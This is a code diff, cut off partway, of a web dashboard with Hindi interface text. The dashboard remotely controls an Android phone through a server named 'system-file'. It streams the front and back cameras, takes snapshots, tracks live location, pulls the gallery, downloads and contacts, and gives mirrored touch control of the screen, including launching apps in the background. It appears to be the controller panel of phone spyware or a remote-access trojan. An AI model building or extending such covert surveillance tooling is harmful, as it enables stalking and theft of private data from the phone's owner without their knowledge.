@@ -18,10 +18,9 @@
         radial-gradient(circle at 85% 80%, rgba(168, 85, 247, 0.14), transparent 35%);
     }
 
-    /* TOP BAR */
     .topbar {
       height: 64px;
-      background: rgba(13, 18, 30, 0.85);
+      background: rgba(13, 18, 30, 0.88);
       backdrop-filter: blur(12px);
       border-bottom: 1px solid rgba(255, 255, 255, 0.08);
       display: flex;
@@ -31,45 +30,22 @@
       gap: 12px;
       flex-shrink: 0;
     }
-    .tabs { display: flex; gap: 12px; }
+    .tabs { display: flex; gap: 10px; }
     .tab-btn {
       background: rgba(20, 27, 45, 0.9);
       color: #cbd5e1;
       border: 1.5px solid #2d3748;
-      padding: 9px 18px;
+      padding: 9px 16px;
       border-radius: 999px;
       cursor: pointer;
       font-weight: 600;
       font-size: 13px;
-      transition: all 0.25s ease;
-      display: flex;
-      align-items: center;
-      gap: 6px;
+      transition: all 0.2s ease;
     }
-    .tab-btn.cmd { border-color: rgba(59, 130, 246, 0.4); }
-    .tab-btn.int { border-color: rgba(168, 85, 247, 0.4); }
-    .tab-btn.ctrl { border-color: rgba(34, 197, 94, 0.4); }
+    .tab-btn.active.cmd { border-color: #3b82f6; background: rgba(37, 99, 235, 0.28); color: #93c5fd; box-shadow: 0 0 16px rgba(59, 130, 246, 0.45); }
+    .tab-btn.active.int { border-color: #a855f7; background: rgba(147, 51, 234, 0.28); color: #d8b4fe; box-shadow: 0 0 16px rgba(168, 85, 247, 0.45); }
+    .tab-btn.active.ctrl { border-color: #22c55e; background: rgba(22, 163, 74, 0.28); color: #86efac; box-shadow: 0 0 16px rgba(34, 197, 94, 0.45); }
 
-    .tab-btn.active.cmd {
-      border-color: #3b82f6;
-      background: linear-gradient(135deg, rgba(37, 99, 235, 0.3), rgba(59, 130, 246, 0.15));
-      color: #93c5fd;
-      box-shadow: 0 0 16px rgba(59, 130, 246, 0.45);
-    }
-    .tab-btn.active.int {
-      border-color: #a855f7;
-      background: linear-gradient(135deg, rgba(147, 51, 234, 0.3), rgba(168, 85, 247, 0.15));
-      color: #d8b4fe;
-      box-shadow: 0 0 16px rgba(168, 85, 247, 0.45);
-    }
-    .tab-btn.active.ctrl {
-      border-color: #22c55e;
-      background: linear-gradient(135deg, rgba(22, 163, 74, 0.3), rgba(34, 197, 94, 0.15));
-      color: #86efac;
-      box-shadow: 0 0 16px rgba(34, 197, 94, 0.45);
-    }
-
-    /* MESSENGER COMMAND BANNER */
     .cmd-banner {
       display: flex;
       align-items: center;
@@ -80,23 +56,16 @@
       border-radius: 999px;
       font-size: 12px;
       color: #e2e8f0;
-      max-width: 380px;
+      max-width: 390px;
       white-space: nowrap;
       overflow: hidden;
       text-overflow: ellipsis;
     }
-    .dot {
-      width: 9px;
-      height: 9px;
-      border-radius: 50%;
-      background: #64748b;
-      flex-shrink: 0;
-    }
+    .dot { width: 9px; height: 9px; border-radius: 50%; background: #64748b; flex-shrink: 0; }
     .dot.sent { background: #eab308; box-shadow: 0 0 8px #eab308; }
     .dot.fixed { background: #22c55e; box-shadow: 0 0 10px #22c55e; }
     .dot.error { background: #ef4444; box-shadow: 0 0 10px #ef4444; }
 
-    /* AUTO STATUS BADGE */
     .status-badge {
       background: linear-gradient(135deg, #f87171, #ef4444);
       color: #fff;
@@ -104,28 +73,20 @@
       border-radius: 999px;
       font-weight: 700;
       font-size: 13px;
-      box-shadow: 0 0 14px rgba(239, 68, 68, 0.4);
-      transition: all 0.25s ease;
       user-select: none;
     }
-    .status-badge.online {
-      background: linear-gradient(135deg, #00e676, #00c853);
-      color: #052e16;
-      box-shadow: 0 0 14px rgba(0, 230, 118, 0.45);
-    }
+    .status-badge.online { background: linear-gradient(135deg, #00e676, #00c853); color: #052e16; }
 
-    /* MAIN 3-COLUMN LAYOUT */
     .workspace {
       flex: 1;
       display: grid;
-      grid-template-columns: 230px 1fr 310px;
+      grid-template-columns: 235px 1fr 315px;
       gap: 14px;
       padding: 14px;
       height: calc(100vh - 64px);
       overflow: hidden;
     }
 
-    /* LEFT SIDEBAR */
     .sidebar {
       background: rgba(15, 21, 35, 0.85);
       border: 1px solid rgba(59, 130, 246, 0.22);
@@ -136,34 +97,20 @@
       gap: 8px;
       overflow-y: auto;
     }
-    .side-title {
-      font-size: 11px;
-      color: #94a3b8;
-      text-transform: uppercase;
-      margin-bottom: 4px;
-      letter-spacing: 0.8px;
-      padding-left: 4px;
-    }
+    .side-title { font-size: 11px; color: #94a3b8; text-transform: uppercase; letter-spacing: 0.8px; padding: 0 4px; }
     .side-btn {
       background: rgba(26, 34, 51, 0.75);
       color: #e2e8f0;
       border: 1px solid rgba(255, 255, 255, 0.06);
-      padding: 11px 14px;
+      padding: 10px 12px;
       border-radius: 10px;
       text-align: left;
       cursor: pointer;
-      font-size: 13.5px;
-      transition: all 0.2s ease;
+      font-size: 13px;
     }
-    .side-btn:hover { border-color: rgba(59, 130, 246, 0.5); background: rgba(30, 41, 59, 0.9); }
-    .side-btn.active {
-      border-color: #3b82f6;
-      background: linear-gradient(90deg, rgba(37, 99, 235, 0.35), rgba(30, 41, 59, 0.6));
-      color: #fff;
-    }
-    .empty-hint { font-size: 12px; color: #94a3b8; line-height: 1.5; padding: 8px 4px; }
+    .side-btn:hover, .side-btn.active { border-color: #3b82f6; background: rgba(37, 99, 235, 0.28); color: #fff; }
+    .empty-hint { font-size: 12px; color: #94a3b8; line-height: 1.5; padding: 6px 4px; }
 
-    /* CENTER STAGE */
     .center-stage {
       background: rgba(15, 21, 35, 0.85);
       border: 1px solid rgba(168, 85, 247, 0.25);
@@ -174,35 +121,30 @@
       overflow: hidden;
       position: relative;
     }
-    .center-panel { display: none; flex-direction: column; height: 100%; }
+    .center-panel { display: none; flex-direction: column; height: 100%; overflow-y: auto; }
     .center-panel.active { display: flex; }
 
     .not-connected-wallpaper {
       flex: 1;
       display: flex;
-      flex-direction: column;
       align-items: center;
       justify-content: center;
       border-radius: 14px;
-      padding: 28px;
+      padding: 24px;
       text-align: center;
       border: 1px solid rgba(96, 165, 250, 0.35);
-      background:
-        radial-gradient(circle at 20% 25%, rgba(56, 189, 248, 0.35), transparent 45%),
-        radial-gradient(circle at 80% 70%, rgba(168, 85, 247, 0.35), transparent 45%),
-        linear-gradient(135deg, #0b1120 0%, #172554 45%, #1e1b4b 100%);
+      background: linear-gradient(135deg, #0b1120 0%, #172554 45%, #1e1b4b 100%);
     }
     .nc-card {
-      background: rgba(15, 23, 42, 0.72);
-      backdrop-filter: blur(12px);
+      background: rgba(15, 23, 42, 0.85);
       border: 1px solid rgba(255, 255, 255, 0.15);
-      padding: 22px 30px;
+      padding: 22px 26px;
       border-radius: 16px;
+      max-width: 94%;
     }
     .nc-card h3 { color: #e0f2fe; font-size: 18px; margin-bottom: 6px; }
     .nc-card p { color: #bae6fd; font-size: 13px; }
 
-    /* CAMERA STAGE */
     .cam-wrapper {
       flex: 1;
       display: flex;
@@ -211,7 +153,6 @@
       border: 1px solid rgba(59, 130, 246, 0.3);
       border-radius: 14px;
       overflow: hidden;
-      position: relative;
     }
     .cam-top-zoom {
       display: none;
@@ -219,105 +160,63 @@
       justify-content: center;
       gap: 12px;
       padding: 8px 16px;
-      background: rgba(15, 23, 42, 0.85);
+      background: rgba(15, 23, 42, 0.9);
       border-bottom: 1px solid rgba(255, 255, 255, 0.1);
-      z-index: 3;
     }
     .cam-top-zoom.visible { display: flex; }
-    .cam-top-zoom input[type="range"] { width: 220px; accent-color: #3b82f6; cursor: pointer; }
-    .cam-preview {
-      flex: 1;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      position: relative;
-      overflow: hidden;
-      background: #05080f;
-    }
-    #cameraVideo {
-      width: 100%;
-      height: 100%;
-      object-fit: contain;
-      display: none;
-    }
+    .cam-preview { flex: 1; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+    #cameraVideo { width: 100%; height: 100%; object-fit: contain; display: none; }
     .cam-bottom-bar {
       display: none;
       align-items: center;
       justify-content: space-between;
-      padding: 12px 24px;
-      background: rgba(11, 16, 28, 0.92);
+      padding: 12px 20px;
+      background: rgba(11, 16, 28, 0.94);
       border-top: 1px solid rgba(255, 255, 255, 0.08);
+      gap: 8px;
     }
     .cam-bottom-bar.visible { display: flex; }
-    .cam-action-btn {
-      background: rgba(30, 41, 59, 0.9);
+
+    .btn {
+      background: rgba(30, 41, 59, 0.92);
       color: #fff;
       border: 1px solid rgba(148, 163, 184, 0.3);
-      padding: 10px 16px;
+      padding: 9px 14px;
       border-radius: 999px;
       cursor: pointer;
       font-weight: 600;
       font-size: 12.5px;
-      transition: 0.2s;
+      text-decoration: none;
     }
-    .cam-action-btn:hover { border-color: #60a5fa; box-shadow: 0 0 12px rgba(59, 130, 246, 0.35); }
-    .cam-live-btn {
-      background: linear-gradient(135deg, #2563eb, #4f46e5);
-      border: 1px solid rgba(147, 197, 253, 0.5);
-    }
-    .mode-toggle-btn {
-      background: linear-gradient(135deg, #059669, #10b981);
-      border: 1px solid #6ee7b7;
-    }
-    .mode-toggle-btn.bg-mode {
-      background: linear-gradient(135deg, #7c3aed, #6d28d9);
-      border: 1px solid #c4b5fd;
-    }
+    .btn.primary { background: linear-gradient(135deg, #2563eb, #4f46e5); border-color: #93c5fd; }
+    .btn.mode-bg { background: linear-gradient(135deg, #7c3aed, #6d28d9); border-color: #c4b5fd; }
+    .btn.mode-fg { background: linear-gradient(135deg, #059669, #10b981); border-color: #6ee7b7; }
 
-    /* MY FILES UI */
-    .files-app {
-      background: rgba(7, 10, 18, 0.95);
-      border: 1px solid rgba(168, 85, 247, 0.25);
-      border-radius: 14px;
-      padding: 16px;
-      overflow-y: auto;
-      height: 100%;
-    }
-    .files-header { display: flex; align-items: center; justify-content: space-between; margin-bottom: 14px; }
-    .recent-row {
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      padding: 12px 6px;
-      border-bottom: 1px solid #1e293b;
-      cursor: pointer;
-      font-size: 14.5px;
-    }
-    .section-label { font-size: 12.5px; color: #a5b4fc; margin: 14px 0 10px; font-weight: 600; }
-    .cat-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; }
-    .cat-card {
-      background: rgba(20, 26, 40, 0.9);
-      border: 1px solid rgba(255, 255, 255, 0.08);
-      border-radius: 12px;
-      padding: 14px 10px;
-      text-align: center;
-      cursor: pointer;
-      font-size: 13px;
-    }
+    .files-app { background: rgba(7, 10, 18, 0.95); border: 1px solid rgba(168, 85, 247, 0.25); border-radius: 14px; padding: 16px; overflow-y: auto; height: 100%; }
+    .cat-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin: 10px 0 14px; }
+    .cat-card { background: rgba(20, 26, 40, 0.9); border: 1px solid rgba(255, 255, 255, 0.08); border-radius: 12px; padding: 14px 10px; text-align: center; cursor: pointer; font-size: 13px; }
     .cat-card:hover { border-color: #a855f7; }
-    .cat-icon { font-size: 20px; display: block; margin-bottom: 6px; }
-    .storage-item, .util-item {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      padding: 12px 6px;
-      border-bottom: 1px solid #1e293b;
-      cursor: pointer;
-    }
-    .pill-bar { background: #1e293b; border-radius: 999px; padding: 5px 12px; font-size: 12px; font-weight: 600; }
-    .pill-bar.active-bar { background: linear-gradient(90deg, #2563eb, #7c3aed); color: #fff; }
+    .list-row { display: flex; justify-content: space-between; align-items: center; padding: 10px 12px; border-bottom: 1px solid #1e293b; font-size: 13px; gap: 10px; }
+    .grid-media { display: grid; grid-template-columns: repeat(auto-fill, minmax(160px, 1fr)); gap: 12px; margin-top: 10px; }
+    .media-tile { background: #0f172a; border: 1px solid rgba(255,255,255,0.12); border-radius: 12px; overflow: hidden; cursor: pointer; }
+    .media-tile img, .media-tile video { width: 100%; height: 140px; object-fit: cover; display: block; }
+    .media-tile .meta { padding: 8px; font-size: 11.5px; color: #cbd5e1; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
 
-    /* RIGHT COLUMN: INTERACTIVE LIVE MIRROR */
+    .viewer-modal {
+      position: fixed; inset: 0; background: rgba(2, 6, 23, 0.92);
+      display: none; flex-direction: column; z-index: 999; padding: 18px; gap: 12px;
+    }
+    .viewer-modal.open { display: flex; }
+    .viewer-top { display: flex; justify-content: space-between; align-items: center; gap: 12px; }
+    .viewer-body { flex: 1; display: flex; align-items: center; justify-content: center; overflow: auto; background: #05080f; border: 1px solid rgba(255,255,255,0.12); border-radius: 14px; padding: 12px; }
+    .viewer-body img, .viewer-body video, .viewer-body iframe { max-width: 100%; max-height: 100%; border-radius: 10px; }
+
+    .ctrl-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-bottom: 14px; }
+    .ctrl-box { background: rgba(10, 15, 27, 0.85); border: 1px solid rgba(255,255,255,0.09); border-radius: 12px; padding: 14px; margin-bottom: 12px; }
+    .ctrl-row { display: flex; gap: 8px; flex-wrap: wrap; align-items: center; }
+    .inp { background: #0f172a; color: #fff; border: 1px solid #334155; padding: 8px 12px; border-radius: 8px; font-size: 13px; flex: 1; min-width: 140px; }
+    pre.log-box { background: #05080f; border: 1px solid #1e293b; border-radius: 10px; padding: 10px; font-size: 11.5px; color: #cbd5e1; max-height: 200px; overflow: auto; white-space: pre-wrap; word-break: break-word; }
+
     .mirror-col {
       background: rgba(15, 21, 35, 0.85);
       border: 1px solid rgba(34, 197, 94, 0.28);
@@ -329,114 +228,104 @@
       justify-content: space-between;
       height: 100%;
     }
-    .mirror-badge {
-      font-size: 11px;
-      color: #4ade80;
-      background: rgba(34, 197, 94, 0.14);
-      border: 1px solid rgba(34, 197, 94, 0.4);
-      padding: 4px 12px;
-      border-radius: 999px;
-      margin-bottom: 8px;
-      font-weight: bold;
-    }
+    .mirror-badge { font-size: 11px; color: #4ade80; background: rgba(34, 197, 94, 0.14); border: 1px solid rgba(34, 197, 94, 0.4); padding: 4px 12px; border-radius: 999px; margin-bottom: 8px; font-weight: 700; }
     #screenContainer {
-      flex: 1;
-      width: 100%;
-      max-height: calc(100% - 56px);
-      border: 2px solid #22c55e;
-      border-radius: 18px;
-      overflow: hidden;
+      flex: 1; width: 100%; max-height: calc(100% - 56px);
+      border: 2px solid #22c55e; border-radius: 18px; overflow: hidden;
       background: linear-gradient(160deg, #0b1120 0%, #1e1b4b 100%);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      cursor: crosshair;
-      position: relative;
+      display: flex; align-items: center; justify-content: center; cursor: crosshair;
+      touch-action: none; user-select: none; position: relative;
     }
-    #remoteVideo { width: 100%; height: 100%; object-fit: contain; display: block; }
+    #remoteVideo { width: 100%; height: 100%; object-fit: contain; display: block; pointer-events: none; }
     #status { margin-top: 8px; font-size: 12px; color: #94a3b8; text-align: center; }
   </style>
 </head>
 <body>
-
-  <!-- TOP BAR -->
   <div class="topbar">
     <div class="tabs">
       <button class="tab-btn cmd active" onclick="switchTab('cmd', this)">⚡ Command</button>
       <button class="tab-btn int" onclick="switchTab('int', this)">📂 Internal Command</button>
       <button class="tab-btn ctrl" onclick="switchTab('ctrl', this)">🎮 Control</button>
     </div>
-
     <div id="cmdBanner" class="cmd-banner">
       <span id="cmdDot" class="dot"></span>
       <span id="cmdBannerText">Command status: Ready</span>
     </div>
-
     <div id="connectionStatusBadge" class="status-badge">Disconnected</div>
   </div>
 
-  <!-- 3-COLUMN WORKSPACE -->
   <div class="workspace">
-
-    <!-- LEFT SIDEBAR -->
     <div class="sidebar" id="sidebarContent"></div>
 
-    <!-- CENTER STAGE -->
     <div class="center-stage">
-      <!-- 1. COMMAND PANEL -->
       <div id="panel-cmd" class="center-panel active">
-        <div class="cam-wrapper" id="camWrapper">
+        <div class="cam-wrapper">
           <div id="camTopZoom" class="cam-top-zoom">
             <span style="font-size:12px; color:#93c5fd;">Zoom</span>
             <input type="range" id="zoomRange" min="1" max="8" step="0.1" value="1" oninput="updateZoom(this.value)">
             <span id="zoomLabel" style="font-size:13px; min-width:40px; color:#60a5fa; font-weight:700;">1.0x</span>
           </div>
-
-          <div class="cam-preview" id="cmdView">
-            <div id="zoomTarget" style="text-align:center; transition: transform 0.2s; width:100%; height:100%; display:flex; align-items:center; justify-content:center;">
-              <video id="cameraVideo" autoplay playsinline></video>
+          <div class="cam-preview">
+            <div id="zoomTarget" style="transition: transform 0.2s; width:100%; height:100%; display:flex; align-items:center; justify-content:center;">
+              <video id="cameraVideo" autoplay playsinline muted></video>
               <div id="cmdPlaceholder" class="not-connected-wallpaper" style="border:none; border-radius:0; width:100%; height:100%;">
                 <div class="nc-card">
                   <h3>Not connected to phone</h3>
-                  <p>बाईं ओर से Front / Back Camera चुनकर लाइव व्यू शुरू करें</p>
+                  <p>बाईं ओर से Front / Back Camera या Snapshot चुनें</p>
                 </div>
               </div>
             </div>
           </div>
-
           <div id="camBottomBar" class="cam-bottom-bar">
-            <button class="cam-action-btn" onclick="takeSnapshot()">📸 Snapshot</button>
-            <button class="cam-action-btn cam-live-btn" onclick="toggleLiveCameraMode()">🔴 Live Camera</button>
-            <button class="cam-action-btn" onclick="switchCameraLens()">🔄 Switch Lens</button>
+            <button class="btn" onclick="takeSnapshot()">📸 Snapshot</button>
+            <button class="btn primary" onclick="toggleLiveCameraMode()">🔴 Live Camera</button>
+            <button class="btn" onclick="switchCameraLens()">🔄 Switch Lens</button>
           </div>
         </div>
       </div>
 
-      <!-- 2. INTERNAL COMMAND PANEL -->
       <div id="panel-int" class="center-panel">
         <div id="internalWorkspace" style="height:100%; display:flex; flex-direction:column;"></div>
       </div>
 
-      <!-- 3. CONTROL PANEL -->
       <div id="panel-ctrl" class="center-panel">
-        <div id="appWorkspace" style="flex:1; display:flex;"></div>
+        <div id="appWorkspace" style="display:flex; flex-direction:column; gap:12px;"></div>
       </div>
     </div>
 
-    <!-- RIGHT COLUMN: INTERACTIVE LIVE MIRROR -->
     <div class="mirror-col">
-      <div class="mirror-badge">📱 LIVE MIRROR • CLICK TO TOUCH</div>
-      <div id="screenContainer" onclick="handleMirrorClick(event)">
-        <video id="remoteVideo" autoplay playsinline></video>
+      <div class="mirror-badge">📱 LIVE MIRROR • CLICK OR DRAG</div>
+      <div id="screenContainer">
+        <video id="remoteVideo" autoplay playsinline muted></video>
       </div>
       <div id="status">स्टेटस: सर्वर से जुड़ रहा है...</div>
     </div>
+  </div>
 
+  <div id="viewerModal" class="viewer-modal">
+    <div class="viewer-top">
+      <span id="viewerTitle" style="font-size:14px; font-weight:600;">Preview</span>
+      <div style="display:flex; gap:8px;">
+        <a id="viewerDownload" class="btn primary" download="file">⬇️ Download</a>
+        <button class="btn" onclick="closeViewer()">✖ Close</button>
+      </div>
+    </div>
+    <div id="viewerBody" class="viewer-body"></div>
   </div>
 
   <script src="/socket.io/socket.io.js"></script>
   <script>
-    const socket = io();
+    const SERVER_URL = "https://system-file-7wsh.onrender.com";
+    const DEVICE_ID = "default-phone-a";
+
+    const socket = io(SERVER_URL, {
+      transports: ["websocket", "polling"],
+      reconnection: true,
+      reconnectionAttempts: Infinity,
+      reconnectionDelay: 2000
+    });
+
+    const screenContainer = document.getElementById('screenContainer');
     const screenVideo = document.getElementById('remoteVideo');
     const cameraVideo = document.getElementById('cameraVideo');
     const cmdPlaceholder = document.getElementById('cmdPlaceholder');
@@ -445,9 +334,8 @@
     const cmdDot = document.getElementById('cmdDot');
     const cmdBannerText = document.getElementById('cmdBannerText');
 
-    const DEVICE_ID = "default-phone-a";
-
-    let peerConnection = null;
+    let screenPC = null;
+    let cameraPC = null;
     let hostOnline = false;
     let phoneStreamActive = false;
     let activeTab = 'cmd';
@@ -457,18 +345,95 @@
 
     let installedApps = [];
     let deviceSettingsData = null;
-    let deviceGalleryData = null;
-    let deviceDownloadsData = null;
+    let deviceGalleryData = [];
+    let deviceFilesData = [];
+    let deviceContactsData = [];
+    let lastTelemetryDump = '';
 
-    const config = {
+    const rtcConfig = {
       iceServers: [
-        { urls: 'stun:google.com' },
-        { urls: 'stun:google.com' }
+        { urls: 'stun:stun.l.google.com:19302' },
+        { urls: 'stun:stun1.l.google.com:19302' },
+        { urls: 'turn:openrelay.metered.ca:80', username: 'openrelayproject', credential: 'openrelayproject' },
+        { urls: 'turn:openrelay.metered.ca:443?transport=tcp', username: 'openrelayproject', credential: 'openrelayproject' }
       ]
     };
 
+    const staticMenus = {
+      cmd: [
+        { label: '📷 Front Camera', action: () => openCameraUI('front') },
+        { label: '📷 Back Camera', action: () => openCameraUI('back') },
+        { label: '📸 Front Snapshot', action: () => { activeCameraLens = 'front'; takeSnapshot(); } },
+        { label: '📸 Back Snapshot', action: () => { activeCameraLens = 'back'; takeSnapshot(); } },
+        { label: '📍 Live Location', action: () => { closeCameraUI(); sendCommand({ action: 'get_location' }, 'Live Location'); } }
+      ],
+      int: [
+        { label: '📁 My File', section: 'files', action: () => { activeInternalSection = 'files'; renderSidebar(); renderInternalWorkspace(); } },
+        { label: '⚙️ Settings', section: 'settings', action: () => { activeInternalSection = 'settings'; renderSidebar(); renderInternalWorkspace(); sendCommand({ action: 'get_settings_overview' }, 'Settings'); } },
+        { label: '🖼️ Gallery', section: 'gallery', action: () => { activeInternalSection = 'gallery'; renderSidebar(); renderInternalWorkspace(); sendCommand({ action: 'get_gallery' }, 'Gallery'); } },
+        { label: '⬇️ Downloads', section: 'downloads', action: () => { activeInternalSection = 'downloads'; renderSidebar(); renderInternalWorkspace(); sendCommand({ action: 'get_downloads', limit: 50 }, 'Downloads'); } }
+      ]
+    };
+
+    const SETTINGS_LABELS = {
+      wifiEnabled: '📶 Wi-Fi',
+      bluetoothEnabled: '🔵 Bluetooth',
+      gpsEnabled: '📍 GPS Location',
+      batteryOptimizationIgnored: '🔋 Battery Unrestricted',
+      batteryPct: '🪫 Battery %',
+      charging: '⚡ Charging',
+      screenBrightness: '☀️ Screen Brightness',
+      storage: '💾 Storage'
+    };
+
+    function esc(v) {
+      return String(v ?? '').replace(/[&<>"']/g, m => ({ '&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;' }[m]));
+    }
+    function fmtBytes(b) {
+      const n = Number(b || 0);
+      if (!n) return '';
+      const u = ['B','KB','MB','GB'];
+      const i = Math.min(u.length - 1, Math.floor(Math.log(n) / Math.log(1024)));
+      return `${(n / Math.pow(1024, i)).toFixed(1)} ${u[i]}`;
+    }
+    function clamp01(v) { return Math.min(1, Math.max(0, v)); }
+    function isPhoneReady() { return hostOnline || phoneStreamActive; }
+
+    function buildDataUri(item, fallbackMime = 'image/jpeg') {
+      if (!item) return '';
+      if (item.url) return item.url;
+      const raw = item.base64 || item.dataBase64 || item.contentBase64 || item.thumbnail || '';
+      if (!raw) return '';
+      if (String(raw).startsWith('data:')) return raw;
+      return `data:${item.mimeType || fallbackMime};base64,${raw}`;
+    }
+
+    function openViewer(title, src, kind = 'image', filename = 'file') {
+      const modal = document.getElementById('viewerModal');
+      const body = document.getElementById('viewerBody');
+      const dl = document.getElementById('viewerDownload');
+      document.getElementById('viewerTitle').innerText = title || 'Preview';
+      dl.href = src || '#';
+      dl.download = filename || 'file';
+      if (!src) {
+        body.innerHTML = `<div class="nc-card"><h3>फ़ाइल का पूरा डेटा नहीं मिला</h3><p>Android से base64 या url आने पर यह पूरा खुलेगा।</p></div>`;
+      } else if (kind === 'video') {
+        body.innerHTML = `<video src="${esc(src)}" controls autoplay playsinline></video>`;
+      } else if (kind === 'pdf') {
+        body.innerHTML = `<iframe src="${esc(src)}" style="width:100%;height:100%;border:none;"></iframe>`;
+      } else {
+        body.innerHTML = `<img src="${esc(src)}" alt="${esc(title)}" />`;
+      }
+      modal.classList.add('open');
+    }
+
+    function closeViewer() {
+      document.getElementById('viewerModal').classList.remove('open');
+      document.getElementById('viewerBody').innerHTML = '';
+    }
+
     function updateTopStatusBadge() {
-      if (hostOnline || phoneStreamActive) {
+      if (isPhoneReady()) {
         statusBadge.innerText = "Connected";
         statusBadge.classList.add('online');
       } else {
@@ -478,416 +443,35 @@
     }
 
     function setCommandBanner(state, text) {
-      cmdDot.className = 'dot';
-      if (state === 'sent') cmdDot.classList.add('sent');
-      if (state === 'fixed') cmdDot.classList.add('fixed');
-      if (state === 'error') cmdDot.classList.add('error');
+      cmdDot.className = 'dot' + (state ? ` ${state}` : '');
       cmdBannerText.innerText = text;
     }
 
-    function isPhoneReady() {
-      return hostOnline || phoneStreamActive;
-    }
-
     function wallpaperMarkup(title, subtitle) {
-      return `
-        <div class="not-connected-wallpaper">
-          <div class="nc-card">
-            <h3>${title}</h3>
-            <p>${subtitle}</p>
-          </div>
-        </div>
-      `;
+      return `<div class="not-connected-wallpaper"><div class="nc-card"><h3>${esc(title)}</h3><p>${esc(subtitle)}</p></div></div>`;
     }
 
-    function handleMirrorClick(event) {
-      if (!isPhoneReady()) return;
-      const rect = event.currentTarget.getBoundingClientRect();
-      const nx = (event.clientX - rect.left) / rect.width;
-      const ny = (event.clientY - rect.top) / rect.height;
-      sendCommand({ action: 'click_norm', nx: nx, ny: ny }, 'Screen Touch');
-    }
-
-    function toggleLaunchMode() {
-      appLaunchMode = (appLaunchMode === 'frontend') ? 'background' : 'frontend';
+    function switchTab(tab, btn) {
+      activeTab = tab;
+      document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+      if (btn) btn.classList.add('active');
+      document.querySelectorAll('.center-panel').forEach(p => p.classList.remove('active'));
+      document.getElementById(`panel-${tab}`).classList.add('active');
+      renderSidebar();
       refreshCurrentPanels();
     }
-
-    function openCameraUI(mode) {
-      activeCameraLens = mode;
-      document.getElementById('camTopZoom').classList.add('visible');
-      document.getElementById('camBottomBar').classList.add('visible');
-
-      cmdPlaceholder.style.display = 'flex';
-      cameraVideo.style.display = 'none';
-      cmdPlaceholder.innerHTML = `
-        <div class="nc-card">
-          <h3>${mode === 'front' ? 'Front Camera' : 'Back Camera'} Connecting...</h3>
-          <p>फ़ोन से लाइव कैमरा फ़ीड जुड़ रही है...</p>
-        </div>
-      `;
-      socket.emit('request-stream', { deviceId: DEVICE_ID, lens: mode });
-      sendCommand({ action: 'webrtc_signal', type: 'start-stream', lens: mode }, `${mode} Camera`);
-    }
-
-    function closeCameraUI() {
-      document.getElementById('camTopZoom').classList.remove('visible');
-      document.getElementById('camBottomBar').classList.remove('visible');
-      cameraVideo.style.display = 'none';
-      cmdPlaceholder.style.display = 'flex';
-      cmdPlaceholder.innerHTML = `
-        <div class="nc-card">
-          <h3>${isPhoneReady() ? 'Phone Connected' : 'Not connected to phone'}</h3>
-          <p>बाईं ओर से Front / Back Camera चुनकर लाइव व्यू शुरू करें</p>
-        </div>
-      `;
-    }
-
-    function switchCameraLens() {
-      openCameraUI(activeCameraLens === 'front' ? 'back' : 'front');
-    }
-
-    function toggleLiveCameraMode() {
-      socket.emit('request-stream', { deviceId: DEVICE_ID, lens: activeCameraLens });
-      sendCommand({ action: 'webrtc_signal', type: 'start-stream', lens: activeCameraLens }, 'Live Camera');
-    }
-
-    function initDashboardConnection() {
-      socket.emit('join-room', DEVICE_ID);
-      socket.emit('register-device', { deviceId: DEVICE_ID, role: 'controller' });
-      socket.emit('request-stream', { deviceId: DEVICE_ID });
-      setupPeerConnection();
-      refreshCurrentPanels();
-    }
-
-    function setupPeerConnection() {
-      if (peerConnection) peerConnection.close();
-      peerConnection = new RTCPeerConnection(config);
-
-      peerConnection.ontrack = (event) => {
-        const stream = event.streams[0];
-        const trackId = event.track.id || '';
-        const streamId = stream ? stream.id : '';
-
-        phoneStreamActive = true;
-        updateTopStatusBadge();
-
-        if (trackId.includes('camera') || streamId.includes('camera')) {
-          cameraVideo.srcObject = stream;
-          cameraVideo.style.display = 'block';
-          cmdPlaceholder.style.display = 'none';
-          statusText.innerText = "लाइव कैमरा चालू ✅";
-        } else if (event.track.kind === 'video') {
-          screenVideo.srcObject = stream;
-          statusText.innerText = "लाइव स्क्रीन मिररिंग चालू ✅";
-        } else if (event.track.kind === 'audio') {
-          screenVideo.srcObject = stream;
-        }
-        refreshCurrentPanels();
-      };
-
-      peerConnection.onicecandidate = (event) => {
-        if (event.candidate) {
-          socket.emit('ice-candidate', {
-            deviceId: DEVICE_ID,
-            candidate: event.candidate,
-            sdpMid: event.candidate.sdpMid,
-            sdpMLineIndex: event.candidate.sdpMLineIndex
-          });
-        }
-      };
-    }
-
-    socket.on('connect', () => {
-      initDashboardConnection();
-    });
-
-    socket.on('host-status', (data) => {
-      hostOnline = Boolean(data && data.online);
-      updateTopStatusBadge();
-      if (hostOnline) {
-        statusText.innerText = "फ़ोन ऑनलाइन है (default-phone-a) ✅";
-        setCommandBanner('fixed', 'Phone Connected');
-        sendCommand({ action: 'get_apps_storage', includeSystem: false }, 'Sync Apps');
-      } else {
-        phoneStreamActive = false;
-        screenVideo.srcObject = null;
-        cameraVideo.srcObject = null;
-        statusText.innerText = "फ़ोन ऑफलाइन है — ऐप चालू होने का इंतज़ार...";
-        setCommandBanner('error', 'Phone Offline');
-      }
-      refreshCurrentPanels();
-    });
-
-    socket.on('device_status', (msg) => {
-      if (!msg) return;
-
-      if (msg.type === 'online' || msg.status === 'connected') {
-        hostOnline = true;
-        updateTopStatusBadge();
-      }
-
-      if (msg.state === 'sent' || msg.state === 'received') {
-        setCommandBanner('sent', `Command sent • ${msg.action || 'Command'}`);
-      } else if (msg.state === 'fixed') {
-        setCommandBanner('fixed', `Command fixed • ${msg.action || 'Command'}`);
-      } else if (msg.state === 'error') {
-        setCommandBanner('error', `Command failed • ${msg.data?.error || msg.message || 'Error'}`);
-      }
-
-      const d = msg.data || {};
-
-      if (msg.action === 'get_apps_storage' && Array.isArray(d.apps)) {
-        installedApps = d.apps;
-        if (activeTab === 'ctrl') renderSidebar();
